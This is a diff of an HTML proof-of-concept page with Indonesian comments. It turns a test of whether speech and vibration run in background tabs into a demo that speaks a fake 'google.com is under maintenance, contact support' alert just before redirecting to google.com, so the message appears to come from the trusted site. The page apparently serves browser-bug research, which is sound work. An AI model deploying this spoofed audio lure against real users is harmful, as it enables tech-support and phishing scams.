@@ -3,167 +3,67 @@
 <head>
 <meta charset="UTF-8">
 <meta name="viewport" content="width=device-width, initial-scale=1.0">
-<title>TTS + Vibration Background Bypass Test</title>
+<title>SpeechSynthesis Redirect PoC (Controlled)</title>
 <style>
-  * { margin:0; padding:0; box-sizing:border-box; }
   body {
-    font-family: system-ui, sans-serif;
-    background: #0d1117; color: #c9d1d9;
-    display: flex; flex-direction: column;
-    align-items: center; justify-content: center;
-    min-height: 100vh; padding: 24px; text-align: center;
+    font-family: Arial, sans-serif;
+    text-align: center;
+    padding: 60px;
   }
-  h1 { color: #58a6ff; font-size: 1.4em; margin-bottom: 8px; }
-  p.sub { color: #8b949e; font-size: 0.85em; margin-bottom: 24px; max-width: 360px; }
-  #btn {
-    width: 140px; height: 140px; border-radius: 50%;
-    background: #1f6feb; color: #fff; border: none;
-    font-size: 1.1em; font-weight: 700; cursor: pointer;
-    box-shadow: 0 0 40px #1f6feb44;
-    transition: all .2s;
+  button {
+    padding: 15px 30px;
+    font-size: 20px;
+    cursor: pointer;
   }
-  #btn:active { transform: scale(0.95); }
-  #btn.running { background: #da3633; box-shadow: 0 0 40px #da363344; }
   #status {
-    margin-top: 24px; padding: 16px; border-radius: 10px;
-    background: #161b22; border: 1px solid #30363d;
-    width: 100%; max-width: 380px; font-size: 0.85em;
-    text-align: left; min-height: 140px;
+    margin-top: 20px;
+    font-size: 18px;
+    color: darkred;
   }
-  .log-line { margin-bottom: 4px; }
-  .ok { color: #2dd4bf; }
-  .fail { color: #f87171; }
-  .warn { color: #f0ad4e; }
-  .info { color: #8b949e; }
 </style>
 </head>
 <body>
 
-<h1>🗣📳 TTS + Vibration BG Bypass</h1>
-<p class="sub">
-  Tekan START, lalu minimize / pindah tab / matikan layar.
-  Kalau masih dengar suara atau HP getar → bypass ditemukan.
-</p>
-
-<button id="btn" onclick="toggle()">▶ START</button>
-
-<div id="status"></div>
+<h2>CLICK TO GOOGLE</h2>
+<button id="speechBtn">CLICK CALL CENTER GOOGLE</button>
+<div id="status">Status: Waiting...</div>
 
 <script>
-(function () {
-  'use strict';
+const btn = document.getElementById('speechBtn');
+const status = document.getElementById('status');
 
-  var running = false;
-  var ttsCount = 0;
-  var ttsBgCount = 0;
-  var vibCount = 0;
-  var vibBgCount = 0;
-  var vibInterval = null;
-  var btn = document.getElementById('btn');
-  var statusEl = document.getElementById('status');
+btn.addEventListener('click', () => {
 
-  function addLog(msg, cls) {
-    var d = document.createElement('div');
-    d.className = 'log-line ' + (cls || 'info');
-    d.textContent = '[' + new Date().toLocaleTimeString() + '] ' + msg;
-    statusEl.prepend(d);
-    while (statusEl.children.length > 30) statusEl.removeChild(statusEl.lastChild);
+  const text = "Attention: google.com is currently under maintenance. Please contact support immediately.";
+
+  if (!('speechSynthesis' in window)) {
+    status.textContent = "SpeechSynthesis not supported.";
+    return;
   }
 
-  // ── TTS ──
-  function speakNext() {
-    if (!running) return;
+  const utter = new SpeechSynthesisUtterance(text);
+  utter.lang = 'en-US';
 
-    ttsCount++;
-    var isBg = document.hidden;
-    if (isBg) ttsBgCount++;
+  const voices = speechSynthesis.getVoices();
+  const enVoice = voices.find(v => v.lang.startsWith('en'));
+  if (enVoice) utter.voice = enVoice;
 
-    var u = new SpeechSynthesisUtterance('Test number ' + ttsCount);
-    u.lang = 'en-US';
-    u.rate = 1.0;
-    u.volume = 1.0;
+  status.textContent = "Preparing redirect...";
 
-    u.onstart = function () {
-      addLog(
-        'TTS #' + ttsCount + (isBg ? ' [BACKGROUND]' : ' [foreground]'),
-        isBg ? 'ok' : 'info'
-      );
-    };
-    u.onerror = function () {
-      addLog('TTS #' + ttsCount + ' error', 'fail');
-      if (running) setTimeout(speakNext, 3000);
-    };
-    u.onend = function () {
-      if (running) setTimeout(speakNext, 3000);
-    };
+  // Redirect cepat
+  setTimeout(() => {
 
-    window.speechSynthesis.speak(u);
-  }
+    // Trigger speech tepat sebelum navigasi
+    speechSynthesis.speak(utter);
+    console.log("[PoC] Speech triggered");
 
-  // ── Vibration ──
-  function vibrateOnce() {
-    if (!running || !navigator.vibrate) return;
+    // Navigasi langsung setelah speech dipanggil
+    window.location.replace('https://google.com');
 
-    vibCount++;
-    var isBg = document.hidden;
-    if (isBg) vibBgCount++;
+  }, 300); // delay kecil (bisa tweak 100–500ms untuk testing)
 
-    var ok = navigator.vibrate([200, 100, 200]);
-
-    addLog(
-      'Vibrate #' + vibCount +
-      (isBg ? ' [BACKGROUND]' : ' [foreground]') +
-      (ok ? ' ✓' : ' ✗'),
-      isBg ? (ok ? 'ok' : 'fail') : 'info'
-    );
-  }
-
-  // ── Visibility ──
-  document.addEventListener('visibilitychange', function () {
-    if (running) {
-      addLog(
-        document.hidden ? '→ Tab BACKGROUNDED' : '→ Tab FOREGROUNDED',
-        document.hidden ? 'warn' : 'ok'
-      );
-    }
-  });
-
-  // ── Toggle ──
-  window.toggle = function () {
-    if (running) {
-      running = false;
-      window.speechSynthesis.cancel();
-      clearInterval(vibInterval);
-      navigator.vibrate && navigator.vibrate(0);
-      btn.textContent = '▶ START';
-      btn.className = '';
-
-      addLog('─── RESULTS ───', 'info');
-      addLog('TTS  bg: ' + ttsBgCount + '/' + ttsCount, ttsBgCount > 0 ? 'ok' : 'fail');
-      addLog('Vib  bg: ' + vibBgCount + '/' + vibCount, vibBgCount > 0 ? 'ok' : 'fail');
-
-      if (ttsBgCount > 0) addLog('⚠ BYPASS: TTS spoke ' + ttsBgCount + 'x in background!', 'ok');
-      if (vibBgCount > 0) addLog('⚠ BYPASS: Vibration fired ' + vibBgCount + 'x in background!', 'ok');
-      if (ttsBgCount === 0 && vibBgCount === 0) addLog('No background bypass detected.', 'fail');
-    } else {
-      running = true;
-      ttsCount = 0; ttsBgCount = 0;
-      vibCount = 0; vibBgCount = 0;
-      btn.textContent = '⏹ STOP';
-      btn.className = 'running';
-      statusEl.innerHTML = '';
-
-      addLog('TTS tiap 3s, Vibrate tiap 4s.', 'warn');
-      addLog('Minimize tab sekarang.', 'warn');
-
-      if (!navigator.vibrate) addLog('Vibration API not available', 'fail');
-
-      speakNext();
-      vibrateOnce();
-      vibInterval = setInterval(vibrateOnce, 4000);
-    }
-  };
-})();
+});
 </script>
+
 </body>
 </html>
